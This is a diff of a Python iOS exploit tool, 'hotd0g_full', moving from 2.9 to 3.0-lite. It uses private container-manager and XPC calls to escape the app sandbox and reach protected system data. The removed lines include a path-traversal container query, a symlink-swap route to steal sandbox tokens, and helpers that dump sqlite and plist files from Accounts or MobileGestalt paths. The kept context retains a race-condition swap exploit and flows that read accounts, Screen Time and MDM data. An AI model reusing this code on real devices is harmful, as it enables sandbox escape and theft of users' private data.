@@ -12,17 +12,15 @@ import os
 import sys
 import threading
 
-VERSION = "2.9"
+VERSION = "3.0-lite"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
     sys.exit(0)
 
-CLEAN = "--cleanup" in sys.argv[1:]
-RW = "--rw" in sys.argv[1:]
 QUIET = "--quiet" in sys.argv[1:]
 
-RACE = ("--race" in sys.argv[1:]) or CLEAN
+RACE = "--race" in sys.argv[1:]
 
 ADV_TARGET = None
 if "--adv" in sys.argv[1:]:
@@ -52,12 +50,13 @@ MDM_FLOW = "--mdm-flow" in sys.argv[1:]
 ACC_FLOW = "--acc-flow" in sys.argv[1:]
 ST_FLOW = "--st-flow" in sys.argv[1:]
 APPLY = "--apply" in sys.argv[1:]
+LS = "--ls" in sys.argv[1:]
 
 c_void = ctypes.c_void_p
 
 
 def log(*a):
-    if QUIET:
+    if QUIET and not (a and isinstance(a[0], str) and (a[0].startswith("[-]") or a[0].startswith("[!]"))):
         return
     print(*a, flush=True)
 
@@ -139,57 +138,6 @@ log("[*] interface:", hex(iface or 0))
 if not iface:
     sys.exit("[!] interfaceWithProtocol is nil")
 
-
-if "--probe" in sys.argv[1:]:
-    try:
-        log("[*] uname:", os.uname())
-    except Exception as ex:
-        log("[!] uname:", repr(ex))
-    try:
-        NSProcessInfo = objc.objc_getClass(b"NSProcessInfo")
-        pi = msg(NSProcessInfo, "processInfo", c_void)
-        log("[*] OS:", cstr(msg(pi, "operatingSystemVersionString", c_void)))
-    except Exception as ex:
-        log("[!] OS version probe:", repr(ex))
-    try:
-        NSBundle = objc.objc_getClass(b"NSBundle")
-        mb = msg(NSBundle, "mainBundle", c_void)
-        log("[*] bundle:", cstr(msg(mb, "bundleIdentifier", c_void)),
-            cstr(msg(mb, "bundlePath", c_void)))
-    except Exception as ex:
-        log("[!] bundle probe:", repr(ex))
-    try:
-        CF = ctypes.CDLL("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation")
-        Sec = ctypes.CDLL("/System/Library/Frameworks/Security.framework/Security")
-        CF.CFStringCreateWithCString.restype = c_void
-        CF.CFStringCreateWithCString.argtypes = [c_void, ctypes.c_char_p, ctypes.c_uint32]
-        CF.CFCopyDescription.restype = c_void
-        CF.CFCopyDescription.argtypes = [c_void]
-        CF.CFStringGetCString.restype = ctypes.c_bool
-        CF.CFStringGetCString.argtypes = [c_void, ctypes.c_char_p, ctypes.c_long, ctypes.c_uint32]
-        Sec.SecTaskCreateFromSelf.restype = c_void
-        Sec.SecTaskCreateFromSelf.argtypes = [c_void]
-        Sec.SecTaskCopyValueForEntitlement.restype = c_void
-        Sec.SecTaskCopyValueForEntitlement.argtypes = [c_void, c_void, c_void]
-
-        def _cfs(s):
-            return CF.CFStringCreateWithCString(None, s.encode(), 0x08000100)
-
-        def _cftostr(ref):
-            d = CF.CFCopyDescription(ref)
-            buf = ctypes.create_string_buffer(8192)
-            CF.CFStringGetCString(d, buf, 8192, 0x08000100)
-            return buf.value.decode("utf-8", "replace")
-
-        t = Sec.SecTaskCreateFromSelf(None)
-        for key in ("com.apple.security.application-groups",
-                    "application-identifier",
-                    "com.apple.developer.team-identifier"):
-            v = Sec.SecTaskCopyValueForEntitlement(t, _cfs(key), None)
-            log("[*] entitlement %s = %s" % (key, _cftostr(v) if v else "nil"))
-    except Exception as ex:
-        log("[!] entitlement probe failed:", repr(ex))
-    sys.exit(0)
 
 # ---------- raw libxpc connection (no NSXPCConnection, no Python block) ----------
 libxpc = None
@@ -524,244 +472,6 @@ def consume(scope):
     h = _consume(tok)
     log("    sandbox_extension_consume ->", h)
     return h
-
-
-def sqlite_preview(fp):
-    try:
-        import sqlite3
-    except Exception as ex:
-        log("[!] sqlite3 import:", repr(ex))
-        return
-    try:
-        con = sqlite3.connect(fp)
-        cur = con.cursor()
-        tabs = [r[0] for r in cur.execute("select name from sqlite_master where type='table'")]
-        log("[sqlite] tables:", tabs)
-        for t in tabs[:20]:
-            try:
-                cols = [r[1] for r in cur.execute("pragma table_info(\"" + t + "\")")]
-                cnt = cur.execute("select count(*) from \"" + t + "\"").fetchone()[0]
-                log("[sqlite] %s count=%s cols=%s" % (t, cnt, cols[:20]))
-                for row in cur.execute("select * from \"" + t + "\" limit 20"):
-                    log("   ", repr(row)[:800])
-            except Exception as ex:
-                log("[!] sqlite table", t, repr(ex))
-        con.close()
-    except Exception as ex:
-        log("[!] sqlite:", repr(ex))
-
-
-def read_preview(fp, limit=8192):
-    try:
-        sz = os.path.getsize(fp)
-    except OSError as ex:
-        log("[!] stat file:", fp, repr(ex))
-        return
-    log("[file]", fp, "size", sz)
-    try:
-        with open(fp, "rb") as fh:
-            data = fh.read(limit)
-    except OSError as ex:
-        log("[!] read file:", repr(ex))
-        return
-    if data.startswith(b"SQLite format 3"):
-        sqlite_preview(fp)
-        return
-    if data.startswith(b"bplist") or data.lstrip().startswith(b"<?xml"):
-        try:
-            import plistlib
-            with open(fp, "rb") as fh2:
-                full = fh2.read(2000000)
-            pl = plistlib.loads(full)
-            log("[plist]", repr(pl)[:8000])
-        except Exception as ex:
-            log("[!] plist:", repr(ex))
-    try:
-        log(data.decode("utf-8")[:4000])
-    except Exception:
-        log("[binary]")
-        log("[hex]", data[:256].hex())
-
-
-def show_target(p, dump=False, depth=0):
-    log("[*] show target:", p)
-    if os.path.isdir(p):
-        try:
-            es = os.listdir(p)
-            log("[+] LISTED", len(es), "entries:", es[:100])
-            for nm in es[:100]:
-                fp = p + "/" + nm
-                try:
-                    st = os.stat(fp)
-                    log("   %s %-55s %d bytes" % ("d" if os.path.isdir(fp) else "-", nm, st.st_size))
-                except OSError:
-                    log("   ", nm)
-            if dump:
-                for nm in es:
-                    fp = p + "/" + nm
-                    try:
-                        if os.path.isdir(fp):
-                            if depth < 4:
-                                show_target(fp, True, depth + 1)
-                        elif os.path.isfile(fp):
-                            read_preview(fp)
-                    except OSError as ex:
-                        log("[!] dump", nm, repr(ex))
-        except OSError as ex:
-            log("[!] listdir:", repr(ex))
-    elif os.path.isfile(p):
-        read_preview(p)
-    else:
-        log("[-] not found:", p)
-
-
-_SEEN_DUP = [
-    "5F01CC31-02EA-48C7-BC01-DE9E3BECDF96",
-    "0E5108DA-9FC0-4EF2-A26A-ECA25A90F80A",
-    "D124D6FE-D172-4810-B6FC-38FA48C1E6CF",
-    "24A62513-AAFD-4586-B363-775A7D649A8E",
-    "B9F4D6E2-2FE0-43C8-9133-3F91326DD2EB",
-    "AE950151-0D8C-47BC-8125-2E6FC41CA6E2",
-    "C07F1265-34FE-4F94-ADBF-D992C5B47336",
-    "CA768131-562F-4A0E-AA95-BF22CA3A1DAD",
-    "A9AAA916-9C1E-4558-A231-34C14CFD4368",
-    "4A9FB301-C52F-438D-A62D-28E30CCAC2D3",
-    "2DB600FA-6BDE-4B8A-B72F-CF602D2D9531",
-]
-
-
-def rw_report(target, protect=False):
-    """Concise read/write test. NEVER writes to existing files."""
-    import hashlib
-    emit("")
-    emit("=== READ/WRITE %s ===" % target)
-    try:
-        names = sorted(os.listdir(target))
-    except Exception as ex:
-        emit("READ  FAIL  %r" % (ex,))
-        return
-    emit("LIST  OK    %d entries" % len(names))
-
-    def snap():
-        out = {}
-        for nm in names:
-            fp = target + "/" + nm
-            if os.path.isfile(fp) and not os.path.islink(fp):
-                try:
-                    with open(fp, "rb") as fh:
-                        out[nm] = hashlib.sha256(fh.read()).hexdigest()
-                except OSError:
-                    pass
-        return out
-
-    before = snap() if protect else None
-    for nm in names[:60]:
-        fp = target + "/" + nm
-        try:
-            if os.path.isdir(fp) and not os.path.islink(fp):
-                emit("  DIR      %s" % nm)
-            elif os.path.isfile(fp):
-                with open(fp, "rb") as fh:
-                    fh.read(16)
-                emit("  READ OK  %-38s %d B" % (nm, os.path.getsize(fp)))
-            else:
-                emit("  OTHER    %s" % nm)
-        except Exception as ex:
-            emit("  READ FAIL %s %r" % (nm, ex))
-
-    tf = target + "/.hotd0g_rw_%d" % os.getpid()
-    payload = b"hotd0g-rw-test\n"
-    try:
-        with open(tf, "wb") as fh:
-            fh.write(payload)
-        with open(tf, "rb") as fh:
-            got = fh.read()
-        os.unlink(tf)
-        emit("WRITE OK    temp file create+read+" + ("verify" if got == payload else "MISMATCH") + "+delete")
-    except Exception as ex:
-        emit("WRITE FAIL  %r" % (ex,))
-        try:
-            os.unlink(tf)
-        except OSError:
-            pass
-    if protect:
-        after = snap()
-        if before == after:
-            emit("ACCOUNT FILES UNCHANGED  OK")
-        else:
-            bad = [k for k in set(before) | set(after) if before.get(k) != after.get(k)]
-            emit("ACCOUNT FILES CHANGED !! " + repr(bad))
-
-
-def cleanup_duplicates(AP, grp, keep):
-    import shutil
-    import plistlib
-    emit("")
-    emit("=== CLEANUP AppGroup ===")
-    try:
-        names = os.listdir(AP)
-    except Exception as ex:
-        emit("listdir FAIL %r" % (ex,))
-        return
-    ok = 0
-    err = 0
-    matches = []
-    for nm in names:
-        if nm.startswith(".hotd0g_"):
-            continue
-        p = AP + "/" + nm
-        try:
-            if os.path.islink(p) or not os.path.isdir(p):
-                continue
-        except OSError:
-            continue
-        meta = p + "/.com.apple.mobile_container_manager.metadata.plist"
-        try:
-            with open(meta, "rb") as fh:
-                md = plistlib.load(fh)
-            ok += 1
-            if md.get("MCMMetadataIdentifier") == grp:
-                matches.append(nm)
-        except Exception:
-            err += 1
-    emit("metadata ok=%d err=%d  match %s: %d" % (ok, err, grp, len(matches)))
-    if not matches:
-        matches = [u for u in _SEEN_DUP if os.path.isdir(AP + "/" + u)]
-        emit("fallback known UUIDs: %d" % len(matches))
-    base = os.path.basename(keep.rstrip("/"))
-    extras = [nm for nm in matches if nm != base]
-    removed = 0
-    parked = 0
-    for nm in extras:
-        p = AP + "/" + nm
-        if os.path.dirname(os.path.normpath(p)) != os.path.normpath(AP):
-            continue
-        try:
-            shutil.rmtree(p)
-            removed += 1
-        except Exception as ex1:
-            dst = AP + "/.hotd0g_trash_" + nm
-            try:
-                if os.path.lexists(dst):
-                    dst = dst + "_%d" % os.getpid()
-                os.rename(p, dst)
-                parked += 1
-            except Exception as ex2:
-                emit("  remove+park FAIL %s %r / %r" % (nm, ex1, ex2))
-    leftovers = 0
-    for nm in list(os.listdir(AP)):
-        if nm.startswith(".hotd0g_") and not nm.startswith(".hotd0g_trash_"):
-            p = AP + "/" + nm
-            try:
-                if os.path.isdir(p) and not os.path.islink(p):
-                    shutil.rmtree(p)
-                else:
-                    os.unlink(p)
-                leftovers += 1
-            except OSError:
-                pass
-    emit("CLEANUP: %d duplicate containers deleted, %d parked as .hotd0g_trash_*, %d temp items removed, kept %s" % (
-        removed, parked, leftovers, base))
 
 
 def app_group_ids():
@@ -1215,175 +925,6 @@ if "--skip-mdm" in sys.argv[1:] and APPLY:
     _mark_flow("mdm")
 
 
-# ================= --c13: no-AppGroup class-13 path traversal =================
-if C13_TARGET:
-    try:
-        CM = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
-    except OSError as ex:
-        sys.exit("[!] containermanager: %r" % (ex,))
-    CM.container_query_create.restype = c_void
-    CM.container_query_create.argtypes = []
-    CM.container_query_free.argtypes = [c_void]
-    CM.container_query_set_class.argtypes = [c_void, ctypes.c_uint64]
-    CM.container_query_set_group_identifiers.argtypes = [c_void, c_void]
-    CM.container_query_operation_set_part.argtypes = [c_void, ctypes.c_uint64]
-    CM.container_query_operation_set_flags.argtypes = [c_void, ctypes.c_uint64]
-    CM.container_query_get_single_result.restype = c_void
-    CM.container_query_get_single_result.argtypes = [c_void]
-    CM.container_object_get_path.restype = ctypes.c_char_p
-    CM.container_object_get_path.argtypes = [c_void]
-    CM.container_copy_sandbox_token.restype = c_void
-    CM.container_copy_sandbox_token.argtypes = [c_void]
-    CM.container_query_operation_set_part_domain.argtypes = [c_void, ctypes.c_char_p]
-    CM.container_query_operation_set_part_domain.restype = None
-    libc = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
-    libc.free.argtypes = [c_void]
-
-    q = CM.container_query_create()
-    arr = libxpc.xpc_array_create(None, 0)
-    libxpc.xpc_array_append_value(arr, libxpc.xpc_string_create(b"systemgroup.com.apple.mobilegestaltcache"))
-    CM.container_query_set_class(q, 13)
-    CM.container_query_set_group_identifiers(q, arr)
-    CM.container_query_operation_set_part(q, 3)
-    trav = "../../../../../../../../" + C13_TARGET
-    CM.container_query_operation_set_part_domain(q, trav.encode("utf-8"))
-    CM.container_query_operation_set_flags(q, 0x8000000000)
-    res = CM.container_query_get_single_result(q)
-    log("[*] c13 result:", bool(res))
-    tok = None
-    if res:
-        pp = CM.container_object_get_path(res)
-        if pp:
-            log("[*] c13 path:", pp.decode("utf-8", "replace"))
-        tp = CM.container_copy_sandbox_token(res)
-        if tp:
-            tok = ctypes.string_at(tp).decode("utf-8", "replace")
-            libc.free(tp)
-    if not tok:
-        sys.exit("[-] c13: no token (patched on this iOS, or path not accessible)")
-    h = _consume(tok.encode()) if _consume else -1
-    log("[*] c13 consume handle:", h)
-    if RW:
-        rw_report(C13_TARGET)
-    elif "--dump" in sys.argv[1:]:
-        show_target(C13_TARGET, dump=True)
-    else:
-        show_target(C13_TARGET)
-    sys.exit(0)
-
-# ================= optional route: SystemGroup MobileGestalt (splork) =================
-if "--adv" in sys.argv[1:]:
-    MG_CACHES = ADV_TARGET or "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches"
-    try:
-        CM = ctypes.CDLL("/usr/lib/system/libsystem_containermanager.dylib")
-    except OSError as ex:
-        sys.exit("[!] containermanager: %r" % (ex,))
-    CM.container_query_create.restype = c_void
-    CM.container_query_create.argtypes = []
-    CM.container_query_free.argtypes = [c_void]
-    CM.container_query_set_class.argtypes = [c_void, ctypes.c_uint64]
-    CM.container_query_set_group_identifiers.argtypes = [c_void, c_void]
-    CM.container_query_operation_set_part.argtypes = [c_void, ctypes.c_uint64]
-    CM.container_query_operation_set_flags.argtypes = [c_void, ctypes.c_uint64]
-    CM.container_query_get_single_result.restype = c_void
-    CM.container_query_get_single_result.argtypes = [c_void]
-    CM.container_object_get_path.restype = ctypes.c_char_p
-    CM.container_object_get_path.argtypes = [c_void]
-    CM.container_copy_sandbox_token.restype = c_void
-    CM.container_copy_sandbox_token.argtypes = [c_void]
-    libc = ctypes.CDLL("/usr/lib/libSystem.B.dylib")
-    libc.free.argtypes = [c_void]
-
-    def _group_array(g):
-        arr = libxpc.xpc_array_create(None, 0)
-        st = libxpc.xpc_string_create(g.encode())
-        libxpc.xpc_array_append_value(arr, st)
-        return arr
-
-    def _query(g, part, flags):
-        q = CM.container_query_create()
-        if not q:
-            return None, None
-        CM.container_query_set_class(q, 7)
-        CM.container_query_set_group_identifiers(q, _group_array(g))
-        CM.container_query_operation_set_part(q, part)
-        CM.container_query_operation_set_flags(q, flags)
-        res = CM.container_query_get_single_result(q)
-        path = None
-        if res:
-            pp = CM.container_object_get_path(res)
-            if pp:
-                path = pp.decode("utf-8", "replace")
-        tok = None
-        if res:
-            tp = CM.container_copy_sandbox_token(res)
-            if tp:
-                tok = ctypes.string_at(tp).decode("utf-8", "replace")
-                libc.free(tp)
-        CM.container_query_free(q)
-        return path, tok
-
-    groups = chosen_groups()
-    log("[*] bundle=%s  app groups=%s" % (current_bundle_id(), groups))
-    chosen = None
-    for g in groups:
-        path, _ = _query(g, 0, 0x900000001)
-        log("[*] app group", g, "container:", path)
-        if path:
-            chosen = (g, path)
-            break
-    if not chosen:
-        sys.exit("[-] no App Group container found (app has no com.apple.security.application-groups entitlement?)")
-    g, container = chosen
-    caches = container + "/Library/Caches"
-    backup = caches + ".hotd0g_bak"
-    token = None
-    try:
-        try:
-            os.makedirs(container + "/Library", exist_ok=True)
-        except Exception as ex:
-            log("[!] mkdir Library:", repr(ex))
-        if os.path.islink(caches):
-            os.unlink(caches)
-        if not os.path.exists(caches):
-            os.makedirs(caches)
-        if os.path.exists(backup):
-            log("[!] backup already exists:", backup)
-        else:
-            os.rename(caches, backup)
-            os.symlink(MG_CACHES, caches)
-            log("[*] Caches symlink installed ->", MG_CACHES)
-            for flags in (0x8100000000, 0x0900000000, 0x0800000000):
-                path, tok = _query(g, 3, flags)
-                log("[*] query flags=0x%x path=%s token=%s" % (
-                    flags, path, "yes" if tok else "no"))
-                if tok:
-                    log("[*] token path:", next((p for p in tok.split(";") if p.startswith("/")), "?"))
-                    log("[*] token preview:", tok[:200])
-                    token = tok
-                    break
-    finally:
-        try:
-            if os.path.islink(caches):
-                os.unlink(caches)
-            if os.path.exists(backup) and not os.path.exists(caches):
-                os.rename(backup, caches)
-                log("[*] restored original Caches")
-        except Exception as ex:
-            log("[!] restore error:", repr(ex))
-    if not token:
-        sys.exit("[-] no token from container_query")
-    h = _consume(token.encode()) if _consume else -1
-    log("[*] advance consume handle:", h)
-    log("[*] MG caches exists=%s readable=%s writable=%s" % (
-        os.path.exists(MG_CACHES), os.access(MG_CACHES, os.R_OK),
-        os.access(MG_CACHES, os.W_OK)))
-    try:
-        show_target(MG_CACHES, dump=("--dump" in sys.argv[1:]))
-    except Exception as ex:
-        log("[-] show_target:", repr(ex))
-    sys.exit(0)
-
 # ================= phase 1: control getVoiceShortcutsWithCompletion: =================
 log("\n===== STAGE 1: control getVoiceShortcutsWithCompletion: =====")
 args = rpc("getVoiceShortcutsWithCompletion:", "v24@0:8@?16", [None],
@@ -1505,20 +1046,23 @@ except Exception as ex:
     log("[-] listdir failed:", repr(ex))
 log("[*] done")
 
-if RW and not RACE:
-    rw_report(TARGET, protect=("Accounts" in TARGET))
-
 if ACC_FLOW and not RACE:
     accounts_flow(TARGET)
 
 if ST_FLOW and not RACE:
     screentime_flow(TARGET)
 
-if "--dump" in sys.argv[1:] and not RACE:
+if LS and not RACE:
     try:
-        show_target(TARGET, dump=True)
+        for nm in sorted(os.listdir(TARGET)):
+            fp = TARGET + "/" + nm
+            try:
+                sz = os.path.getsize(fp)
+            except OSError:
+                sz = -1
+            emit("  %-58s %d" % (nm, sz))
     except Exception as ex:
-        log("[-] show_target:", repr(ex))
+        emit("LS FAIL %r" % (ex,))
 
 # ================= --race: SystemGroup MobileGestalt via App Group swap (27.3+) =================
 if RACE:
@@ -1606,14 +1150,6 @@ if RACE:
     if not candidates:
         sys.exit("[-] no App Group container found")
     grp, container = candidates[0]
-    if CLEAN:
-        cleanup_duplicates(AP, grp, container)
-        try:
-            p9, _ = _q(grp, 0, 0x900000001)
-            emit("after cleanup container:", p9)
-        except Exception as ex:
-            emit("after cleanup query FAIL:", repr(ex))
-        sys.exit(0)
     def race_one(grp, container):
         backup = AP + "/.hotd0g_swap_backup_" + os.path.basename(container)
         try:
@@ -1815,10 +1351,8 @@ if RACE:
     if RACE_TARGET:
         if MDM_FLOW:
             mdm_flow(RACE_TARGET)
-        elif RW:
-            rw_report(RACE_TARGET)
         else:
-            show_target(RACE_TARGET, dump=("--dump" in sys.argv[1:]))
+            log("[!] RACE_TARGET cần dùng với --mdm-flow")
         sys.exit(0)
     log("[*] MG caches exists=%s readable=%s writable=%s" % (
         os.path.exists(MGG), os.access(MGG, os.R_OK), os.access(MGG, os.W_OK)))
